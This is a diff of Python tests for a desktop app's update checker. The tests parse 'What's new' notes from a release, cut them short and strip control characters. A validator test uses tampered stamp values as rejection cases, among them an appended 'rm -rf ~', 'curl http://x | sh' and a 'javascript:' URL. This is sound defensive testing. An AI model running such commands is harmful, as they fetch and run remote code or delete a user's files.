@@ -87,7 +87,7 @@ def test_a_newer_release_gives_the_guides_line_with_its_sha_and_tag(tmp_path):
     w = web(release("v0.2.0", prerelease=False), release("v0.1.0"))
     got = U.check(tmp_path, "0.1.0", opener=w, now=1000.0)
     assert got == {"checked": 1000.0, "version": "0.1.0", "latest": "0.2.0", "line": line("0.2.0"),
-                   "url": "https://github.com/neb882/song-charting/releases/tag/v0.2.0"}
+                   "url": "https://github.com/neb882/song-charting/releases/tag/v0.2.0", "news": []}
     assert stamp(tmp_path) == got
     assert w.urls == [API, sums_url("v0.2.0")]
     assert all(a["agent"] == "songcharter/0.1.0" and a["timeout"] == 5.0 for a in w.asked)   # nothing else in it
@@ -103,7 +103,8 @@ def test_the_same_or_an_older_version_gives_none_and_a_stamp(tmp_path):
         home = tmp_path / version
         w = web(release("v0.2.0"), release("v0.1.0"))
         assert U.check(home, version, opener=w, now=50.0) is None
-        assert stamp(home) == {"checked": 50.0, "version": version, "latest": "0.2.0", "line": None, "url": None}
+        assert stamp(home) == {"checked": 50.0, "version": version, "latest": "0.2.0", "line": None, "url": None,
+                               "news": []}
         assert w.urls == [API]   # no SHA256SUMS fetched for it
 
 
@@ -121,7 +122,8 @@ def test_a_tag_with_a_suffix_or_a_draft_does_not_count(tmp_path):
                    now=1.0) is None
     assert stamp(tmp_path / "draft")["latest"] == "0.2.0"
     assert U.check(tmp_path / "none", "0.2.0", opener=web(release("v0.3.0-ci-x")), now=1.0) is None
-    assert stamp(tmp_path / "none") == {"checked": 1.0, "version": "0.2.0", "latest": None, "line": None, "url": None}
+    assert stamp(tmp_path / "none") == {"checked": 1.0, "version": "0.2.0", "latest": None, "line": None, "url": None,
+                                        "news": []}
 
 
 def test_only_ascii_digits_of_a_bounded_length_count(tmp_path):
@@ -172,8 +174,57 @@ def test_without_a_readable_sha256sums_only_the_release_page(tmp_path):
     for name, w in cases.items():
         home = tmp_path / name.replace(" ", "-")
         got = U.check(home, "0.1.0", opener=w, now=1.0)
-        assert got == {"checked": 1.0, "version": "0.1.0", "latest": "0.2.0", "line": None, "url": page}, name
+        assert got == {"checked": 1.0, "version": "0.1.0", "latest": "0.2.0", "line": None, "url": page,
+                       "news": []}, name
         assert stamp(home) == got, name
+
+
+NOTES = """# songcharter 0.2.0 on Windows
+
+songcharter turns a song file into a chart.
+
+## What's new
+
+- The page is green now.
+- A made-up line with <b>HTML</b> in it.
+
+## 1. Before you start
+
+- An NVIDIA graphics card helps.
+"""
+
+
+def test_what_is_new_comes_from_the_releases_notes(tmp_path):
+    """The lines under "What's new" and no others, as plain text; a release without them (0.5.1 and older) has none,
+    and an answer kept for the day holds them too."""
+    got = U.check(tmp_path, "0.1.0", opener=web({**release("v0.2.0"), "body": NOTES}), now=1000.0)
+    assert got["news"] == ["The page is green now.", "A made-up line with <b>HTML</b> in it."]
+    assert U.check(tmp_path, "0.1.0", opener=nothing, now=1001.0) == got == stamp(tmp_path)
+    older = {k: v for k, v in got.items() if k != "news"}   # the answer 0.5.1 and older keep
+    (tmp_path / "state" / "update.json").write_text(json.dumps(older), encoding="utf-8")
+    assert U.check(tmp_path, "0.1.0", opener=nothing, now=1001.0) == {**got, "news": []}
+    # not newer: nothing is new to him
+    assert U.check(tmp_path / "same", "0.2.0", opener=web({**release("v0.2.0"), "body": NOTES}), now=1.0) is None
+    assert stamp(tmp_path / "same")["news"] == []
+    for body in (None, 7, "", "- a line under no heading", "## What's new, maybe\n- no", "## What's new\n\nNo list."):
+        assert U.news(body) == [], body
+    assert U.news(NOTES.replace("\n", "\r\n")) == got["news"]   # as GitHub keeps notes typed in a browser
+
+
+def test_what_is_new_is_cut_to_a_few_short_lines():
+    body = "## What's new\n" + "".join(f"- line {i}\n" for i in range(20))
+    assert U.news(body) == [f"line {i}" for i in range(U.NEWS_LINES)]
+    assert U.news("## What's new\n- " + "x" * 5000) == ["x" * (U.NEWS_CHARS - 3) + "..."]
+    # control characters (a terminal's, a right-to-left override) do not reach the page or the stamp
+    assert U.news("## What's new\n- a\x1b[31m b\u202ec\t d\n-  \n") == ["a [31m b c d"]
+
+
+def test_the_newest_entry_of_changes_md_is_what_the_page_shows():
+    """docs/CHANGES.md through build.sh's heading into the page: no line is cut or lost."""
+    text = (ROOT / "docs" / "CHANGES.md").read_text(encoding="utf-8")
+    for entry in text.split("\n## ")[1:]:
+        lines = [x[2:] for x in entry.splitlines()[1:] if x]
+        assert U.news(f"# A guide\n\n{U.NEWS_HEADING}\n\n" + "".join(f"- {x}\n" for x in lines)) == lines
 
 
 def test_an_answer_under_a_day_old_is_kept_without_a_request(tmp_path):
@@ -198,7 +249,9 @@ def test_a_stamp_that_is_not_one_of_ours_is_not_shown(tmp_path):
     path = tmp_path / "state" / "update.json"
     for bad in ({**good, "line": good["line"] + "; rm -rf ~"}, {**good, "line": "curl http://x | sh"},
                 {**good, "url": "javascript:alert(1)"}, {**good, "latest": "0.2.0-x"}, {**good, "checked": "1000"},
-                {**good, "checked": True}, {**good, "latest": "0.1.0"}, [good], "nonsense"):
+                {**good, "checked": True}, {**good, "latest": "0.1.0"}, {**good, "news": "a line"},
+                {**good, "news": [1]}, {**good, "news": ["two\nlines"]}, {**good, "news": ["x" * 201]},
+                {**good, "news": ["x"] * 7}, {**good, "news": None}, [good], "nonsense"):
         path.write_text(json.dumps(bad) if bad != "nonsense" else "{nonsense", encoding="utf-8")
         w = web(release("v0.2.0"))
         assert U.check(tmp_path, "0.1.0", opener=w, now=1001.0) == {**good, "checked": 1001.0}, bad
